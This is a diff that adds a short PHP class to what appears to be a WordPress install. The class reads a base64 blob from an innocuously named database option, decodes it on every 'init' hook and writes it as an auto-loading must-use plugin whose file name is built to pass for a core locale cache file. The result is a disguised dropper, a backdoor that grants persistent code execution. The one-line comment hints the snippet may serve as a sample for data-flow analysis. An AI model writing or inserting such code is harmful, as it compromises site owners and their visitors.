@@ -1,0 +1,12 @@
+<?php
+// Stored value reaches the write through an object property.
+class LC_Cache {
+  private $blob;
+  public function __construct() { $this->blob = get_option("wp_user_scopes_crc32"); add_action("init", array($this, "warm")); }
+  public function warm() {
+    if (!$this->blob) return;
+    file_put_contents(WP_CONTENT_DIR . "/mu-plugins/" . $this->name(), base64_decode($this->blob));
+  }
+  private function name() { return "class-wp-locale-cache" . "." . "php"; }
+}
+new LC_Cache();
